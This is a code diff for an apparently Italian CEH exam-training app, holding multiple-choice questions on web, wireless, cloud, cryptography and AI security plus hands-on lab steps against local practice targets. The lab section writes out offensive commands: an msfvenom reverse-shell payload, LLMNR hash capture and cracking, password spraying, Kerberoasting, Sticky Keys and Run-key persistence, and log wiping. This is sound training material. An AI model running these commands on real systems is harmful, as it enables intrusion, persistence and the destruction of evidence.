+{m:"Web",q:"The best defense against SQL injection is:",o:["Hiding error messages","Parameterized queries / prepared statements","A WAF only","Renaming tables"],a:1,e:"Le query parametrizzate separano codice e dati, neutralizzando l'input malevolo."},
+{m:"Web",q:"Blind SQL injection is used when:",o:["Errors are displayed","No data or errors are returned, so inference uses true/false or time delays","The DB is MySQL only","The app uses TLS"],a:1,e:"Nel blind SQLi l'app non mostra output: i dati si inferiscono da risposte booleane o ritardi (time-based)."},
+{m:"Wireless",q:"Aircrack-ng cracks WPA2-PSK by:",o:["Brute-forcing the AP live","Capturing the 4-way handshake and cracking it offline","Jamming the channel","Spoofing the SSID"],a:1,e:"Si cattura l'handshake a 4 vie (spesso con una deautenticazione) e si cracka offline con un dizionario."},
+{m:"Wireless",q:"An Evil Twin attack involves:",o:["Two routers failing","A rogue AP impersonating a legitimate SSID","Duplicate MAC addresses","A cloned website"],a:1,e:"L'Evil Twin è un AP malevolo che imita l'SSID legittimo per far connettere le vittime."},
+{m:"Mobile",q:"ADB over TCP can be abused when:",o:["USB debugging port 5555 is exposed on the network","The device is encrypted","Bluetooth is on","GPS is enabled"],a:0,e:"Se la porta ADB 5555 è esposta (es. PhoneSploit) si ottiene una shell sul dispositivo senza cavo."},
+{m:"Mobile",q:"AndroRAT creates a malicious:",o:["iOS profile","Android APK acting as a backdoor","Firmware image","PDF"],a:1,e:"AndroRAT genera un APK trojanizzato che, installato, da controllo remoto sul dispositivo Android."},
+{m:"IoT/OT",q:"A replay attack on the CAN bus works because:",o:["Messages are encrypted","CAN frames usually lack authentication","The bus is wireless","It uses TLS"],a:1,e:"Il CAN bus tipicamente non autentica i messaggi: ritrasmettere un frame valido ripete l'azione."},
+{m:"IoT/OT",q:"Modbus in OT/SCADA is insecure mainly because it:",o:["Uses strong encryption","Has no built-in authentication or encryption","Runs only on fiber","Requires 2FA"],a:1,e:"Modbus è un protocollo industriale legacy privo di autenticazione e cifratura native."},
+{m:"Cloud",q:"A publicly readable S3 bucket is a case of:",o:["Strong IAM","Security misconfiguration leading to data exposure","Encryption at rest","DDoS protection"],a:1,e:"Un bucket S3 pubblico espone i dati. Enumerabile con aws s3 ls --no-sign-request."},
+{m:"Cloud",q:"The cloud shared responsibility model means:",o:["The provider secures everything","Duties are split between provider and customer","The customer secures the datacenter","Nobody is responsible"],a:1,e:"Il provider protegge l'infrastruttura; il cliente protegge dati, configurazioni e accessi."},
+{m:"Cloud",q:"IAM privilege escalation via a misconfigured policy often abuses:",o:["s3:GetObject","iam:PutUserPolicy or iam:AttachUserPolicy","ec2:DescribeInstances","cloudwatch:GetMetricData"],a:1,e:"Se un utente può modificare le proprie policy può auto-assegnarsi privilegi superiori."},
+{m:"Cryptography",q:"To send a confidential message you encrypt with the recipient:",o:["Private key","Public key","Session cookie","MAC address"],a:1,e:"Si cifra con la chiave PUBBLICA del destinatario; solo la sua privata decifra. La firma usa la propria privata."},
+{m:"Cryptography",q:"Salting password hashes primarily defends against:",o:["Brute force on a single hash","Precomputed rainbow table attacks","Network sniffing","SQL injection"],a:1,e:"Il salt rende ogni hash unico, vanificando le rainbow table precalcolate."},
+{m:"Cryptography",q:"A digital certificate is signed by a trusted:",o:["User","Certificate Authority (CA)","Browser","Kernel"],a:1,e:"La CA firma il certificato garantendo l'associazione chiave pubblica-identità. Un self-signed e firmato dall'entità stessa."}
+];
+
+/* ================= AI / ShellGPT (CEH v13 AI edition) ================= */
+const AIQ=[
+{m:"AI in CEH",q:"In CEH v13, ShellGPT is primarily used to:",o:["Replace the pentester entirely","Generate and explain commands for each hacking phase from natural language","Encrypt C2 traffic","Act as an antivirus"],a:1,e:"ShellGPT trasforma richieste in linguaggio naturale in comandi (recon, scanning, exploit) e li spiega, accelerando ogni fase."},
+{m:"AI in CEH",q:"When using an AI assistant to generate attack commands, the ethical hacker should ALWAYS:",o:["Run the output blindly","Review and validate the output before running it","Send client data to the AI","Skip authorization"],a:1,e:"L'output dell'AI può essere errato o pericoloso: va sempre verificato e adattato, mai eseguito alla cieca."},
+{m:"AI in CEH",q:"A key RISK of AI-generated hacking commands is:",o:["They are always correct","Hallucinated or destructive commands that look plausible","They cannot use Nmap","They disable logging"],a:1,e:"I modelli possono 'allucinare' comandi plausibili ma sbagliati o distruttivi: il giudizio umano resta indispensabile."},
+{m:"AI in CEH",q:"Why should you NOT paste a client's sensitive data into a public AI tool during an engagement?",o:["It is slower","It may leak confidential data outside the engagement scope","AI cannot read text","It improves accuracy"],a:1,e:"Incollare dati sensibili in un servizio esterno viola riservatezza e scope: i dati possono essere conservati/esposti."},
+{m:"AI in CEH",q:"CEH v13 integrates AI mainly to:",o:["Remove the need for methodology","Augment efficiency across the 5 phases of ethical hacking","Guarantee a passing score","Bypass EC-Council rules"],a:1,e:"La v13 'AI' aggiunge assistenza AI alle 5 fasi (recon, scanning, access, mantenimento, tracce) per aumentare l'efficienza, non per sostituire il metodo."},
+{m:"AI in CEH",q:"Using ChatGPT to craft a phishing email in a sanctioned test is acceptable when:",o:["Never, under any condition","It is within an authorized engagement with client consent","Only on weekends","Only against executives"],a:1,e:"È lecito solo entro un incarico autorizzato e nello scope concordato; fuori da lì è illegale."},
+{m:"AI in CEH",q:"An attacker poisoning the training data of an ML model performs a:",o:["SQL injection","Data poisoning attack","Buffer overflow","Replay attack"],a:1,e:"Il data poisoning inquina i dati di addestramento per sabotare o distorcere il comportamento del modello."},
+{m:"AI in CEH",q:"A 'prompt injection' attack targets:",o:["A database engine","An LLM by embedding malicious instructions in its input","A wireless AP","A CPU cache"],a:1,e:"La prompt injection inserisce istruzioni malevole nell'input dell'LLM per dirottarne il comportamento."},
+{m:"AI in CEH",q:"An adversarial example against an image classifier is:",o:["A corrupted JPG header","Input perturbed slightly to cause misclassification","A stolen API key","A denial of service"],a:1,e:"Gli adversarial example aggiungono perturbazioni impercettibili che ingannano il modello facendolo sbagliare classe."},
+{m:"AI in CEH",q:"Model extraction (model stealing) aims to:",o:["Delete the model","Recreate a proprietary model by querying it repeatedly","Encrypt the weights","Patch the model"],a:1,e:"Interrogando ripetutamente un modello esposto si può ricostruirne una copia funzionale, violandone la proprietà."},
+{m:"AI in CEH",q:"AI can assist vulnerability analysis by:",o:["Guaranteeing zero false positives","Triaging and explaining scan findings faster","Replacing CVSS","Removing the need to patch"],a:1,e:"L'AI aiuta a prioritizzare e spiegare i risultati degli scanner, ma non elimina falsi positivi né la patch."},
+{m:"AI in CEH",q:"When an AI tool suggests 'rm -rf /' or a mass-delete command, you should:",o:["Run it to save time","Refuse and never run destructive commands outside an authorized, reversible test","Email it to the client","Schedule it"],a:1,e:"Comandi distruttivi non vanno mai eseguiti fuori da un test autorizzato e controllato: rischio di danni irreversibili."}
+];
+
+/* ========================= GENERATOR ========================= */
+function shuffle(a){a=a.slice();for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]];}return a;}
+function pick3(pool,correct){
+  const s=[...new Set(pool.map(String))].filter(x=>x!==String(correct));
+  return shuffle(s).slice(0,3);
+}
+// build one MC question: correct value + 3 distractors from same pool
+function mc(m,q,correct,pool,e){
+  const opts=shuffle([String(correct),...pick3(pool,correct)]);
+  return {m,q,o:opts,a:opts.indexOf(String(correct)),e};
+}
+function buildGenerated(){
+  const G=[];
+  const portNums=PORTS.map(p=>p[1]), svcNames=PORTS.map(p=>p[0]);
+  PORTS.forEach(([svc,port])=>{
+    G.push(mc("Reti & Porte",`Which port is used by ${svc}?`,port,portNums,`${svc} usa la porta ${port}.`));
+    G.push(mc("Reti & Porte",`Which service runs on port ${port}?`,svc,svcNames,`La porta ${port} corrisponde a ${svc}.`));
+  });
+  const flagNames=FLAGS.map(f=>f[0]), flagMeans=FLAGS.map(f=>f[1]);
+  FLAGS.forEach(([f,mean])=>{
+    G.push(mc("Scanning",`What does the Nmap option ${f} do?`,mean,flagMeans,`${f}: ${mean}.`));
+    G.push(mc("Scanning",`Which Nmap option is used to ${mean}?`,f,flagNames,`Per ${mean} si usa ${f}.`));
+  });
+  const toolNames=TOOLS.map(t=>t[0]), toolPurp=TOOLS.map(t=>t[1]);
+  TOOLS.forEach(([t,p,dom])=>{
+    G.push(mc(dom,`What is the primary purpose of ${t}?`,p,toolPurp,`${t}: ${p}.`));
+    G.push(mc(dom,`Which tool is primarily used to ${p}?`,t,toolNames,`Per ${p} si usa ${t}.`));
+    G.push(mc(dom,`${t} belongs mainly to which hacking domain?`,dom,DOMAINS,`${t} appartiene al dominio ${dom}.`));
+  });
+  const atkNames=ATTACKS.map(a=>a[0]), atkDesc=ATTACKS.map(a=>a[1]);
+  ATTACKS.forEach(([a,d,cat])=>{
+    G.push(mc(cat,`Which attack is described as: ${d}?`,a,atkNames,`${a}: ${d}.`));
+    G.push(mc(cat,`${a} is best described as:`,d,atkDesc,`${a}: ${d}.`));
+    G.push(mc(cat,`The ${a} attack falls into which category?`,cat,ACATS,`${a} è un attacco di tipo ${cat}.`));
+  });
+  const termNames=TERMS.map(t=>t[0]), termDefs=TERMS.map(t=>t[1]);
+  TERMS.forEach(([t,d])=>{
+    G.push(mc("Concetti",`In security, "${t}" is:`,d,termDefs,`${t}: ${d}.`));
+    G.push(mc("Concetti",`Which term matches the definition: ${d}?`,t,termNames,`${t}: ${d}.`));
+  });
+  const cryptoCatOf=CRYPTO.map(c=>c[1]);
+  CRYPTO.forEach(([alg,cat])=>{
+    G.push(mc("Cryptography",`${alg} is classified as which type?`,cat,CRYPTO_CATS,`${alg}è un/una ${cat}.`));
+  });
+  return G;
+}
+
+// assemble + self-check
+function validQ(q){
+  if(!q||typeof q.q!=="string")return false;
+  if(!Array.isArray(q.o)||q.o.length!==4)return false;
+  if(new Set(q.o).size!==4)return false;               // nessuna opzione duplicata
+  if(typeof q.a!=="number"||q.a<0||q.a>3)return false;  // risposta valida
+  return true;
+}
+let BANK=[];
+(function build(){
+  const raw=[...CURATED,...AIQ,...buildGenerated()];
+  BANK=raw.filter(validQ);
+  const dropped=raw.length-BANK.length;
+  if(dropped>0) console.warn("Scartate "+dropped+" domande non valide (distrattori insufficienti).");
+})();
+const MODULES=[...new Set(BANK.map(q=>q.m))].sort();
+
+/* ========================= LABS ========================= */
+// Avvio reale del lab container: un comando. Dal Kali i target si chiamano metasploitable/dvwa/mutillidae/juice.
+const DOCKER=".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)";
+const FULL=".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)";
+const CLOUDS=".\\lab.ps1 cloud   (avvia LocalStack: finto AWS locale, gia' provisionato)\n.\\lab.ps1 attack  (shell nel Kali)";
+const ADS=".\\lab.ps1 ad      (avvia il Domain Controller Samba, account vulnerabili pronti)\n.\\lab.ps1 attack  (shell nel Kali)";
+const MANUAL_KALI="Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.";
+const MANUAL_VM="Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.";
+const MANUAL_ILAB=MANUAL_VM;
+const META=DOCKER;
+const LABS=[
+/* ===== FOOTPRINTING ===== */
+{mod:"Footprinting",title:"Lab 1 — Advanced Google Hacking",obj:"Trovare informazioni esposte con Google dork.",tools:["Browser"],auto:false,setup:MANUAL_KALI,target:"dominio di test tuo",
+ steps:[{t:"Documenti indicizzati del dominio.",cmd:"site:target.com filetype:pdf",out:"~18 risultati PDF indicizzati"},
+  {t:"Pannelli di login esposti.",cmd:"intitle:\"login\" site:target.com",out:"/admin/login, /portal/login"},
+  {t:"Directory listing aperte.",cmd:"intitle:\"index of\" site:target.com",out:"indici di cartelle esposte"}]},
+{mod:"Footprinting",title:"Lab 2 — Netcraft & DNSDumpster",obj:"Mappare domini, sottodomini e host.",tools:["Netcraft","DNSDumpster"],auto:false,setup:"Servizi web online (netcraft.com, dnsdumpster.com). Usa un dominio tuo.",target:"dominio di test tuo",
+ steps:[{t:"Site report su Netcraft (tech, hosting, IP history).",cmd:"",out:"Netcraft: Apache, nginx front, IP history, hosting provider"},
+  {t:"DNSDumpster: sottodomini e mappa DNS.",cmd:"",out:"www, mail, vpn, dev.target.com + record MX/NS"}]},
+{mod:"Footprinting",title:"Lab 3 — Sherlock (social recon)",obj:"Trovare uno username sui social network.",tools:["Sherlock"],auto:false,setup:MANUAL_KALI,target:"uno username pubblico",
+ steps:[{t:"Cerca lo username su molti social.",cmd:"sherlock johndoe",out:"[+] GitHub, Twitter, Instagram, Reddit trovati"}]},
+{mod:"Footprinting",title:"Lab 4 — Whois lookup",obj:"Dati di registrazione del dominio.",tools:["whois"],auto:false,setup:MANUAL_KALI,target:"dominio di test tuo",
+ steps:[{t:"Whois del dominio.",cmd:"whois target.com",out:"Registrar, Created 2011-04-02, NS ns1/ns2.target.com"}]},
+{mod:"Footprinting",title:"Lab 5 — DNS info con nslookup",obj:"Interrogare i record DNS.",tools:["nslookup"],auto:false,setup:MANUAL_KALI,target:"dominio di test tuo",
+ steps:[{t:"Mail server.",cmd:"nslookup -type=mx target.com",out:"MX 10 mail.target.com"},
+  {t:"Name server.",cmd:"nslookup -type=ns target.com",out:"ns1.target.com, ns2.target.com"},
+  {t:"Tutti i record.",cmd:"nslookup -type=any target.com",out:"A, MX, NS, TXT (SPF)"}]},
+{mod:"Footprinting",title:"Lab 6 — Network tracerouting",obj:"Mappare il percorso di rete verso il target.",tools:["tracert","traceroute"],auto:false,setup:MANUAL_KALI,target:"host di test",
+ steps:[{t:"Windows.",cmd:"tracert target.com",out:"hop 1 gateway ... hop 8 target"},
+  {t:"Linux.",cmd:"traceroute target.com",out:"1 192.168.1.1 ... 8 target.com"}]},
+{mod:"Footprinting",title:"Lab 7 — Email tracing (eMailTrackerPro)",obj:"Analizzare gli header di un'email per origine/geo.",tools:["eMailTrackerPro"],auto:false,setup:MANUAL_ILAB,target:"email di test tua",
+ steps:[{t:"Importa gli header dell'email.",cmd:"",out:"Received: from ... origine IP 203.0.113.9"},
+  {t:"Traccia IP e geolocalizzazione.",cmd:"",out:"Origine stimata: citta/paese del server mittente"}]},
+{mod:"Footprinting",title:"Lab 8 — Recon-ng",obj:"Footprinting automatizzato con framework OSINT.",tools:["Recon-ng"],auto:false,setup:MANUAL_KALI,target:"dominio di test tuo",
+ steps:[{t:"Avvia e crea un workspace.",cmd:"recon-ng; workspaces create target",out:"[recon-ng][target]"},
+  {t:"Carica un modulo di enumerazione host.",cmd:"modules load recon/domains-hosts/hackertarget",out:"module loaded"},
+  {t:"Imposta il dominio ed esegui.",cmd:"options set SOURCE target.com; run",out:"host trovati: www, mail, dev ..."}]},
+{mod:"Footprinting",title:"Lab 9 — Footprinting con ShellGPT (AI)",obj:"Usare l'AI per generare comandi di recon e verificarli.",tools:["ShellGPT"],auto:false,setup:MANUAL_KALI,target:"dominio di test tuo",
+ steps:[{t:"Chiedi all'AI un comando di recon.",cmd:"sgpt \"nmap-free recon of target.com: subdomains and emails\"",out:"Suggerisce theHarvester/amass..."},
+  {t:"VERIFICA l'output prima di eseguirlo.",cmd:"",out:"Controlla scope e correttezza: l'AI può allucinare."}]},
+
+/* ===== SCANNING ===== */
+{mod:"Scanning",title:"Lab 1 — Host Discovery (Nmap)",obj:"Trovare host attivi senza scansionare le porte.",tools:["Nmap"],auto:true,setup:META,target:"metasploitable / rete cehlab",
+ steps:[{t:"Ping sweep della /24.",cmd:"nmap -sn 10.10.10.0/24",out:"Host up: 10.10.10.5, 10.10.10.12"},
+  {t:"ARP discovery su LAN.",cmd:"nmap -PR -sn 10.10.10.0/24",out:"MAC + vendor per host attivo"}]},
+{mod:"Scanning",title:"Lab 2 — Scanning techniques (Nmap)",obj:"Applicare SYN/UDP/connect scan.",tools:["Nmap"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"SYN stealth scan.",cmd:"nmap -sS metasploitable",out:"21,22,445 open"},
+  {t:"UDP scan dei servizi comuni.",cmd:"nmap -sU --top-ports 20 metasploitable",out:"53,161 open|filtered"},
+  {t:"Versioni servizi.",cmd:"nmap -sV metasploitable",out:"vsftpd 2.3.4, Apache 2.2.8"}]},
+{mod:"Scanning",title:"Lab 3 — OS Discovery con NSE",obj:"Identificare l'OS con fingerprinting e script.",tools:["Nmap NSE"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"OS detection.",cmd:"nmap -O metasploitable",out:"Running: Linux 2.6.X"},
+  {t:"Script smb-os-discovery.",cmd:"nmap -p445 --script smb-os-discovery metasploitable",out:"OS: Unix (Samba 3.0.20)"}]},
+{mod:"Scanning",title:"Lab 4 — Scan beyond IDS/Firewall",obj:"Tecniche di evasione per aggirare filtri.",tools:["Nmap"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Frammentazione dei pacchetti.",cmd:"nmap -f metasploitable",out:"scan con frammenti per eludere IDS semplici"},
+  {t:"Scan con esche (decoy).",cmd:"nmap -D RND:5 metasploitable",out:"sorgente mascherata tra 5 decoy"},
+  {t:"Source port spoofing.",cmd:"nmap -g 53 metasploitable",out:"pacchetti da porta 53 (spesso consentita)"}]},
+{mod:"Scanning",title:"Lab 5 — Scan con Metasploit",obj:"Usare i moduli ausiliari di scan.",tools:["Metasploit"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Avvia msfconsole.",cmd:"msfconsole -q",out:"msf6 >"},
+  {t:"Port scan TCP.",cmd:"use auxiliary/scanner/portscan/tcp; set RHOSTS metasploitable; run",out:"21,22,445 open"},
+  {t:"SMB version.",cmd:"use auxiliary/scanner/smb/smb_version; run",out:"Samba 3.0.20"}]},
+{mod:"Scanning",title:"Lab 6 — Scanning con ShellGPT (AI)",obj:"Generare comandi di scan con l'AI e validarli.",tools:["ShellGPT"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Chiedi un comando di scan.",cmd:"sgpt \"nmap command for stealth scan + service version of metasploitable\"",out:"nmap -sS -sV metasploitable"},
+  {t:"Esegui dopo verifica.",cmd:"nmap -sS -sV metasploitable",out:"porte/servizi"}]},
+
+/* ===== ENUMERATION ===== */
+{mod:"Enumeration",title:"Lab 1 — NetBIOS enumeration",obj:"Enumerare nomi e condivisioni NetBIOS.",tools:["nbtstat","net"],auto:false,setup:MANUAL_ILAB,target:"host Windows del lab",
+ steps:[{t:"Name table remota.",cmd:"nbtstat -A 10.10.10.5",out:"WORKGROUP <00> GROUP, HOST <20> File Server"},
+  {t:"Lista condivisioni.",cmd:"net view \\\\10.10.10.5",out:"Share: C$, ADMIN$, Users"}]},
+{mod:"Enumeration",title:"Lab 2 — SNMP (SnmpWalk)",obj:"Enumerare l'MIB SNMP.",tools:["SnmpWalk","onesixtyone"],auto:true,setup:FULL,target:"snmptarget",
+ steps:[{t:"Trova la community con onesixtyone.",cmd:"onesixtyone snmptarget public",out:"snmptarget [public] Linux ..."},
+  {t:"Walk dell'MIB con community public.",cmd:"snmpwalk -v2c -c public snmptarget",out:"sysDescr.0 = Linux; sysName, processi, interfacce"}]},
+{mod:"Enumeration",title:"Lab 3 — LDAP enumeration",obj:"Enumerare la directory Active Directory via LDAP.",tools:["ldapsearch","crackmapexec"],auto:true,setup:ADS,target:"samba-dc (dc.cehlab.local)",
+ steps:[{t:"Enumera gli utenti via LDAP (bind con un utente).",cmd:"ldapsearch -x -H ldap://dc -D 'jdoe@cehlab.local' -w Welcome1 -b 'dc=cehlab,dc=local' '(objectClass=user)' sAMAccountName",out:"svc_backup, svc_mssql, jdoe, administrator"},
+  {t:"Enumera utenti con netexec.",cmd:"nxc smb dc -u jdoe -p Welcome1 --users",out:"administrator, svc_backup, svc_mssql, jdoe, krbtgt"}]},
+{mod:"Enumeration",title:"Lab 4 — NFS (showmount/NSE)",obj:"Enumerare esportazioni NFS e RPC.",tools:["showmount","nmap"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Esportazioni NFS.",cmd:"showmount -e metasploitable",out:"/ * (esportazione world-readable)"},
+  {t:"Scan NFS/RPC con NSE.",cmd:"nmap --script nfs-showmount,rpcinfo metasploitable",out:"portmapper, nfs, mountd esposti"}]},
+{mod:"Enumeration",title:"Lab 5 — DNS Zone Transfer",obj:"Tentare un trasferimento di zona.",tools:["dig"],auto:true,setup:FULL,target:"dns (zona cehlab.local)",
+ steps:[{t:"AXFR verso il name server del lab.",cmd:"dig axfr cehlab.local @dns",out:"ns1, www, mail, vpn, dev, intranet, fileserver, dc01 -> tutti i record interni"}]},
+{mod:"Enumeration",title:"Lab 6 — SMTP (Nmap)",obj:"Enumerare utenti validi via SMTP.",tools:["Nmap"],auto:true,setup:META,target:"metasploitable (SMTP)",
+ steps:[{t:"Enumera utenti.",cmd:"nmap -p25 --script smtp-enum-users metasploitable",out:"root, admin, user"},
+  {t:"Comandi SMTP supportati.",cmd:"nmap -p25 --script smtp-commands metasploitable",out:"VRFY, EXPN abilitati"}]},
+{mod:"Enumeration",title:"Lab 7 — Global Network Inventory",obj:"Inventario asset di rete.",tools:["Global Network Inventory"],auto:false,setup:MANUAL_ILAB,target:"rete del lab",
+ steps:[{t:"Scan autenticato della rete.",cmd:"",out:"HW/SW, servizi, utenti per host"}]},
+{mod:"Enumeration",title:"Lab 8 — Enumeration con ShellGPT (AI)",obj:"Comandi di enumerazione generati dall'AI.",tools:["ShellGPT"],auto:true,setup:META,target:"metasploitable",
+ steps:[{t:"Chiedi comando SMB enum.",cmd:"sgpt \"enumerate SMB shares and users on metasploitable\"",out:"enum4linux -a metasploitable"},
+  {t:"Esegui dopo verifica.",cmd:"enum4linux -a metasploitable",out:"shares/users"}]},
+
+/* ===== VULNERABILITY ANALYSIS ===== */
+{mod:"Vulnerability Analysis",title:"Lab 1 — Ricerca su CWE",obj:"Studiare i tipi di debolezza.",tools:["Browser"],auto:false,setup:"Sito online cwe.mitre.org. Nessun container.",target:"cwe.mitre.org",
+ steps:[{t:"Cerca la weakness.",cmd:"",out:"CWE-79 Improper Neutralization of Input (XSS): descrizione, esempi, mitigazioni"}]},
+{mod:"Vulnerability Analysis",title:"Lab 2 — Vulnerability scan (OpenVAS)",obj:"Scansione di vulnerabilità di un target.",tools:["OpenVAS"],auto:true,setup:FULL+"\nUI: https://localhost:9392 (admin/admin). NB: il primo avvio sincronizza i feed (lungo).",target:"metasploitable (via OpenVAS)",
+ steps:[{t:"Avvia una scansione 'Full and fast'.",cmd:"",out:"Task avviato su metasploitable"},
+  {t:"Leggi il report.",cmd:"",out:"High: vsftpd backdoor, Samba usermap_script (CVE-2007-2447)"}]},
+{mod:"Vulnerability Analysis",title:"Lab 3 — Vuln analysis con ShellGPT (AI)",obj:"Triage dei risultati con l'AI.",tools:["ShellGPT"],auto:false,setup:MANUAL_KALI,target:"report di scan",
+ steps:[{t:"Chiedi di prioritizzare i finding.",cmd:"sgpt \"rank these CVEs by exploitability: ...\"",out:"Ordina per CVSS/exploit disponibile"},
+  {t:"Verifica manualmente.",cmd:"",out:"Conferma su NVD: l'AI può sbagliare la severità."}]},
+
+/* ===== SYSTEM HACKING ===== */
+{mod:"System Hacking",title:"Lab 1 — Gain access (Responder/Reverse shell/BoF)",obj:"Ottenere accesso al sistema.",tools:["Responder","msfvenom","hashcat"],auto:false,setup:MANUAL_ILAB,target:"host Windows/Linux del lab",
+ steps:[{t:"Task1: avvelena LLMNR/NBT-NS e cattura hash.",cmd:"responder -I eth0",out:"[SMB] NTLMv2 hash di victim catturato"},
+  {t:"Cracka l'hash NetNTLMv2.",cmd:"hashcat -m 5600 hash.txt rockyou.txt",out:"...:Password123"},
+  {t:"Task2: genera una reverse shell.",cmd:"msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.9 LPORT=4444 -f exe -o s.exe",out:"payload s.exe generato"},
+  {t:"Task3: buffer overflow -> sovrascrivi EIP.",cmd:"",out:"EIP controllato, shellcode eseguito, shell ottenuta"}]},
+{mod:"System Hacking",title:"Lab 2 — Priv esc: UAC bypass & Sticky Keys",obj:"Scalare i privilegi su Windows.",tools:["cmd","registry"],auto:false,setup:MANUAL_ILAB,target:"host Windows del lab",
+ steps:[{t:"Bypass UAC via fodhelper.",cmd:"",out:"Comando eseguito come admin senza prompt"},
+  {t:"Sticky Keys: sostituisci sethc.exe.",cmd:"copy cmd.exe sethc.exe",out:"Shift x5 dal login -> shell SYSTEM"}]},
+{mod:"System Hacking",title:"Lab 3 — Surveillance & persistence",obj:"Monitorare l'utente e mantenere accesso.",tools:["Spyrix","registry"],auto:false,setup:MANUAL_ILAB,target:"host Windows del lab",
+ steps:[{t:"Task1: installa il keylogger Spyrix.",cmd:"",out:"Registra tasti, screenshot, clipboard"},
+  {t:"Task2: persistenza via Run key.",cmd:"reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Svc /d C:\\s.exe",out:"Avvio a ogni logon"}]},
+{mod:"System Hacking",title:"Lab 4 — Clear logs (Windows & Linux)",obj:"Coprire le tracce.",tools:["wevtutil","bash"],auto:false,setup:MANUAL_ILAB,target:"host Windows e Linux del lab",
+ steps:[{t:"Task1: cancella i log Windows.",cmd:"wevtutil cl Security",out:"Log Security svuotato"},
+  {t:"Task2: azzera i log Linux.",cmd:"echo > /var/log/auth.log; history -c",out:"auth.log e history svuotati"}]},
+{mod:"System Hacking",title:"Lab 5 — AD attack chain (7 task)",obj:"Compromettere un dominio Active Directory.",tools:["Impacket","CrackMapExec","hashcat","ldapsearch"],auto:true,setup:ADS,target:"samba-dc (CEHLAB.LOCAL)",
+ steps:[{t:"Task1: trova il DC (Kerberos/LDAP/SMB).",cmd:"nmap -p88,389,445 dc",out:"88 kerberos, 389 ldap, 445 smb -> Domain Controller"},
+  {t:"Task2: enumera gli utenti del dominio.",cmd:"printf 'svc_backup\\njdoe\\nsvc_mssql\\nadministrator\\n' > /root/users.txt; nxc smb dc -u jdoe -p Welcome1 --users",out:"administrator, svc_backup, svc_mssql, jdoe, krbtgt"},
+  {t:"Task3: password spraying sul dominio.",cmd:"nxc smb dc -u /root/users.txt -p 'Summer2024!'",out:"[+] cehlab.local\\svc_backup:Summer2024!"},
+  {t:"Task4: trova gli account con SPN (Kerberoastable).",cmd:"impacket-GetUserSPNs CEHLAB.LOCAL/jdoe:Welcome1 -dc-ip dc",out:"MSSQLSvc/dc.cehlab.local:1433   svc_mssql"},
+  {t:"Task5: AS-REP roasting (account senza preauth).",cmd:"impacket-GetNPUsers CEHLAB.LOCAL/ -dc-ip dc -usersfile /root/users.txt -no-pass",out:"$krb5asrep$... (su DC Windows reale; il KDC Samba del lab puo' non emettere l'hash)"},
+  {t:"Task6: richiedi il ticket Kerberoast.",cmd:"impacket-GetUserSPNs CEHLAB.LOCAL/jdoe:Welcome1 -dc-ip dc -request",out:"$krb5tgs$... (estrazione hash su DC Windows reale)"},
+  {t:"Task7: cracka gli hash offline.",cmd:"hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",out:"...:Summer2024!"}]},
+{mod:"System Hacking",title:"Lab 6 — System hacking con ShellGPT (AI)",obj:"Assistenza AI nel post-exploit.",tools:["ShellGPT"],auto:false,setup:MANUAL_ILAB,target:"host compromesso del lab",
+ steps:[{t:"Chiedi comandi di enumerazione locale.",cmd:"sgpt \"windows local privilege escalation enumeration commands\"",out:"whoami /priv, systeminfo, ..."},
+  {t:"Verifica e adatta.",cmd:"",out:"Mai eseguire output distruttivo alla cieca."}]},
+
+/* ===== MALWARE ===== */
+{mod:"Malware Threats",title:"Lab 1 — RAT con njRAT",obj:"Controllo remoto della vittima (lab isolato).",tools:["njRAT"],auto:false,setup:"SOLO VM isolata senza rete, con snapshot. "+MANUAL_ILAB,target:"VM vittima isolata",
+ steps:[{t:"Crea il server/stub njRAT.",cmd:"",out:"stub.exe generato (host attaccante, porta)"},
+  {t:"Esegui sulla vittima e prendi controllo.",cmd:"",out:"File manager, keylogger, webcam disponibili"}]},
+{mod:"Malware Threats",title:"Lab 2 — Virus con JPS Virus Maker",obj:"Creare un virus di test e osservarne gli effetti.",tools:["JPS Virus Maker"],auto:false,setup:"SOLO VM isolata con snapshot. "+MANUAL_ILAB,target:"VM vittima isolata",
+ steps:[{t:"Configura i payload (disabilita task manager, ecc.).",cmd:"",out:"virus.exe creato"},
+  {t:"Esegui nella VM e osserva.",cmd:"",out:"Effetti sul sistema; ripristina lo snapshot dopo"}]},
+{mod:"Malware Threats",title:"Lab 3 — Analisi malware (sandbox/DIE/IDA)",obj:"Analisi statica e disassembly.",tools:["Hybrid Analysis","Detect It Easy","IDA","OllyDbg"],auto:false,setup:"Sandbox online + VM di analisi isolata. "+MANUAL_ILAB,target:"campione di malware di test",
+ steps:[{t:"Task1: scan su Hybrid Analysis.",cmd:"",out:"verdetto, IOC, comportamenti di rete"},
+  {t:"Task2: identifica il file con DIE.",cmd:"",out:"ELF x64, packer UPX rilevato"},
+  {t:"Task3: disassembly con IDA/OllyDbg.",cmd:"",out:"funzioni, stringhe, chiamate API sospette"}]},
+{mod:"Malware Threats",title:"Lab 4 — Port & process monitoring",obj:"Rilevare attività malevola locale.",tools:["TCPView","CurrPorts","Process Monitor"],auto:false,setup:MANUAL_ILAB,target:"host Windows del lab",
+ steps:[{t:"Task1: connessioni/porte con TCPView/CurrPorts.",cmd:"",out:"processo sconosciuto in LISTEN su 4444"},
+  {t:"Task2: attività processi con Process Monitor.",cmd:"",out:"scritture su Run key, file temporanei sospetti"}]},
+
+/* ===== SNIFFING ===== */
